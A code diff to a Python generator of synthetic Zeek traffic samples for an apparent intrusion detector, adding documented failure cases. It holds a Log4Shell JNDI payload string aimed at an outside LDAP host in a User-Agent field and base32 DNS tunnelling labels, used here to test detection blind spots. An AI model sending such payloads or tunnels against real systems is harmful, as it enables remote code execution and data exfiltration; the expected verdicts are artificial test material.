@@ -29,6 +29,11 @@ SYNTHETIC_SCENARIOS = (
     "novel_burst_ood",
     "ambiguous_probe",
 )
+KNOWN_FAILURE_SCENARIOS = (
+    "log4shell_ua",
+    "dns_tunnel_base32",
+    "r5_corrupted_telemetry",
+)
 
 
 def _blank_row(
@@ -331,11 +336,11 @@ def _build_ambiguous_probe(t0: float) -> tuple[pl.DataFrame, dict[str, Any]]:
         "scenario": "ambiguous_probe",
         "window_id": f"{host}|{slot}",
         "expected_verdict": "anomalous",
-        "expected_reason": "low_confidence",
+        "expected_reason": "ood_knn",
         "true_group": "attack:unknown_probe",
         "description": (
-            "Internal TCP port sweep with plain curl HTTP probes (no Tier-0 signature); neural views reject normal "
-            "below theta while abstaining on closed-world family certainty below tau_m (low_confidence)."
+            "Internal TCP port sweep with plain curl HTTP probes (no Tier-0 signature); Stage-1 Deep kNN distance "
+            "exceeds lambda_ood, so the window escalates via ood_knn."
         ),
     }
     return df, meta
@@ -374,6 +379,179 @@ def generate_synthetic_demo(out_root: Path = Path("samples/demo_synthetic")) -> 
         json.dumps(manifest, indent=1) + "\n", encoding="utf-8", newline="\n"
     )
     logger.bind(scenarios=len(written), out=str(out_root)).info("synthetic demo Zeek suite written")
+    return written
+
+
+def _build_log4shell_ua_failure(t0: float) -> tuple[pl.DataFrame, dict[str, Any]]:
+    """Known failure: routine clinic traffic + Log4Shell JNDI payload in HTTP User-Agent (sub-0.90 text dissent)."""
+    base_df, _ = _build_normal_workstation(t0)
+    host = "192.168.10.31"
+    recs = base_df.with_columns(orig_h=pl.lit(host)).to_dicts()
+    for j in range(2):
+        recs.append(
+            _blank_row(
+                ts=t0 + 115.0 + j * 14.0,
+                orig_h=host,
+                orig_p=52100 + j,
+                resp_h="198.51.100.77",
+                resp_p=80,
+                proto="tcp",
+                service="http",
+                duration=0.08,
+                orig_bytes=310,
+                resp_bytes=1240,
+                conn_state="SF",
+                local_resp=False,
+                has_http=True,
+                http_method="GET",
+                http_host="portal.medclinic.example",
+                http_uri="/login",
+                http_user_agent="${jndi:ldap://198.51.100.77:1389/a}",
+                http_status_code=200,
+                http_request_body_len=0,
+                http_response_body_len=920,
+            )
+        )
+    df = pl.DataFrame(recs, schema=CANONICAL).sort("ts")
+    RECORDS.validate_python(df.to_dicts())
+    slot = int(t0 // 300)
+    meta = {
+        "scenario": "log4shell_ua",
+        "window_id": f"{host}|{slot}",
+        "expected_verdict": "normal",
+        "true_group": "attack:known_failure_log4shell",
+        "expect_dissent_note": True,
+        "description": (
+            "Documented failure mode (4c/5b): Log4Shell JNDI string in HTTP User-Agent over benign-looking "
+            "traffic. Strings view flags high malicious probability (>0.50) below the 0.90 override threshold, "
+            "so the frozen verdict remains normal while TriLens surfaces an explicit yellow dissent_note."
+        ),
+    }
+    return df, meta
+
+
+def _build_dns_tunnel_base32_failure(t0: float) -> tuple[pl.DataFrame, dict[str, Any]]:
+    """Known failure: routine clinic traffic + base32 DNS TXT tunnelling labels (sub-0.90 text dissent)."""
+    base_df, _ = _build_normal_workstation(t0)
+    host = "192.168.10.32"
+    recs = base_df.with_columns(orig_h=pl.lit(host)).to_dicts()
+    b32_chunks = [
+        "mzxw6ytboi2g43dmn5xca3tbmv2ca5dp",
+        "nrqxg5dpojxw64tqn5xca2lom5zgk43f",
+        "on2gc4tunfxgk2lqn5xw42lonf2ca4tb",
+        "krsxg5djmzqw4ylmnfzgk43snf2ca5dt",
+        "jbswy3dpeh2gs4dfojzgk3tqn5xw63lo",
+        "mvzgc4tpojxw45dfmvzgc5dmn5xca3tq",
+    ]
+    for j in range(24):
+        lbl = f"{b32_chunks[j % len(b32_chunks)]}{j:02d}.t.sync-telemetry.example"
+        recs.append(
+            _blank_row(
+                ts=t0 + 20.0 + j * 10.5,
+                orig_h=host,
+                orig_p=53100 + j,
+                resp_h="192.168.10.1",
+                resp_p=53,
+                proto="udp",
+                service="dns",
+                duration=0.018,
+                orig_bytes=92,
+                resp_bytes=210,
+                conn_state="SF",
+                local_resp=True,
+                has_dns=True,
+                dns_query=lbl,
+                dns_qtype=16,
+                dns_rcode=0,
+                dns_AA=False,
+                dns_RD=True,
+                dns_RA=True,
+                dns_rejected=False,
+            )
+        )
+    df = pl.DataFrame(recs, schema=CANONICAL).sort("ts")
+    RECORDS.validate_python(df.to_dicts())
+    slot = int(t0 // 300)
+    meta = {
+        "scenario": "dns_tunnel_base32",
+        "window_id": f"{host}|{slot}",
+        "expected_verdict": "normal",
+        "true_group": "attack:known_failure_dns_tunnel",
+        "expect_dissent_note": False,
+        "description": (
+            "Documented silent blind spot (4c/5b): low-rate base32-encoded DNS TXT tunnelling labels embedded in "
+            "routine workstation traffic. Because base32 DNS tunnelling is absent from training strings and traffic "
+            "stays low-volume, neither fusion nor the strings view flags it (normal, no dissent warning)."
+        ),
+    }
+    return df, meta
+
+
+def _build_r5_corrupted_telemetry(t0: float) -> tuple[pl.DataFrame, dict[str, Any]]:
+    """Known failure mitigated by R5 sanity gate: 20 rows with 100% unset service, OTH state, and null bytes."""
+    host = "192.168.10.33"
+    recs: list[dict[str, Any]] = []
+    for i in range(20):
+        recs.append(
+            _blank_row(
+                ts=t0 + 10.0 + i * 8.0,
+                orig_h=host,
+                orig_p=54100 + i,
+                resp_h=f"198.51.100.{10 + (i % 5)}",
+                resp_p=443,
+                proto="tcp",
+                service=None,
+                duration=None,
+                orig_bytes=None,
+                resp_bytes=None,
+                conn_state="OTH",
+                local_resp=False,
+                orig_pkts=None,
+                orig_ip_bytes=None,
+                resp_pkts=None,
+                resp_ip_bytes=None,
+                missed_bytes=None,
+            )
+        )
+    df = pl.DataFrame(recs, schema=CANONICAL).sort("ts")
+    RECORDS.validate_python(df.to_dicts())
+    meta = {
+        "scenario": "r5_corrupted_telemetry",
+        "window_id": None,
+        "expected_verdict": "cannot_assess",
+        "expected_reason": "degraded_input",
+        "true_group": None,
+        "expect_dissent_note": False,
+        "description": (
+            "Mitigated R5 field-corruption failure (4d): 20 conn rows with 100% unset service, OTH conn_state, "
+            "and null byte fields are intercepted by the input sanity gate as cannot_assess (degraded_input)."
+        ),
+    }
+    return df, meta
+
+
+def generate_known_failure_samples(out_root: Path = Path("samples/known_failures")) -> list[Path]:
+    """Generate the 3 committed synthetic known-failure / sanity-gate Zeek captures + expected.json."""
+    t0 = 1_740_000_000.0
+    builders = [
+        _build_log4shell_ua_failure,
+        _build_dns_tunnel_base32_failure,
+        _build_r5_corrupted_telemetry,
+    ]
+    out_root.mkdir(parents=True, exist_ok=True)
+    written: list[Path] = []
+    manifest: dict[str, dict[str, Any]] = {}
+    for fn in builders:
+        df, meta = fn(t0)
+        name = str(meta["scenario"])
+        target = out_root / name
+        zeek.write_zeek(df, target, fmt="tsv")
+        manifest[name] = meta
+        written.append(target)
+    (out_root / "expected.json").write_text(
+        json.dumps(manifest, indent=1) + "\n", encoding="utf-8", newline="\n"
+    )
+    logger.bind(scenarios=len(written), out=str(out_root)).info("known-failure Zeek samples written")
     return written
 
 
